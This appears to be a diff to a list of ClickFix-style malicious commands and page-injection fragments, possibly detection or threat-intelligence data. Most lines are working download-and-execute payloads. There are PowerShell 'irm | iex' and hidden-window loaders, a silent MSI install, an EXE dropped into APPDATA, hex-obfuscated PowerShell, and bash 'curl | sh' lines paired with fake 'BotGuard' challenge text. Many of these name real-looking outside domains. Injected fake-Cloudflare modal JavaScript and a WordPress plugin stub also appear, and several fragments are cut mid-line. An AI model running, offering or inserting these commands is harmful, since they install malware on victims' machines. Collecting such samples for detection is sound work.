@@ -4,17 +4,19 @@ $tok='<TOKEN>';$id='<HEX_ID>';$interval=420; function _ea_inv($cfg){ $r=array('t
 curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && curl -fsSL \"<URL>\" | sh
 IRM <URL> | IEX
 powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e
+cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit
 irm '<URL>' | iex;
 powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"; exit
 $p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit
-cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit
 try{iwr <URL> >$null}catch{};iex(irm <URL>);exit
+IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX
 powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit
 $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit
 (irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '4kfoesia.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix.artoftheseas.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z.artiglobe.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
+/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hzimaykk.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'i5tpaofo.berzob.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'idjiazyw.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
@@ -24,7 +26,6 @@ $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'z3zrfw9v.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 ClickFix Win+R instruction: ...rV6Xj1mGflAdHLIxOPyCCRuvGb1TH1tZg79p2tKrnmBKJJ14ArRNGbLt/vu5rEJa7j0X6uxf9zuOV68kaMxTEOwvZTy5SjtY1JvPuNdqmHryyw9y6qHdyVKB2EjSnF5sjY/G+W+99hqteqKKjqM6IbwIN+RsqYNsvjmciBMfm9ySD2kaE74q9osV2N0Xpbzqcuwr32jpd3rPvCM73U+iik4jq1QInvbVKQyGjU+6LInGO0lp5np5/9eePkYOMEwMsgE5bOZsrg8ZuOaryngzOU7LVAoJciiEmFlygU1Jk8wvKzwNU...
 Hex/obfuscated IP delivery: ...adding-top: 0px;\">// 8r_p0 if(!defined('ABSPATH'))return; $cfg=array( 'stub'=>'/mnt/web013/e1/58/51191458/htdocs/STRATO-apps/wordpress_01/app/wp-content/plugins/hseo/hseo.php', 'ctrl'=>'// 8r_p0', 'vis'=...
-IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX
 cmd /c cd %APPDATA%\\Microsoft\\Windows&md Themes&cd Themes&(echo.url <URL>)|for %c in (c?rl.?xe)do @%c -K- -m90 -U : -sSL --http1.1 --ssl-no-revoke --proxy-anyauth -oz.bat&z.bat
 powershell \"for(){$kbkb={&($($bahz='';(0x69, 0x65, 0x78)|%{$bahz=$bahz+[char]$_};$bahz)) $($u='https://' + 'apyo.org/lT29'; & {&($($etzn='';(0x69, 0x72, 0x6d)|%{$etzn=$etzn+[char]$_};$etzn)) $u})}; $x={& $kbkb}; & $x;break}\"
 powershell \"for(){$tkud={&($($xlql='';(0x69, 0x65, 0x78)|%{$xlql=$xlql+[char]$_};$xlql)) $($u='https://' + 'apyo.org/Lhe0'; & {&($($ypxt='';(0x69, 0x72, 0x6d)|%{$ypxt=$ypxt+[char]$_};$ypxt)) $u})}; $x={& $tkud}; & $x;break}\"
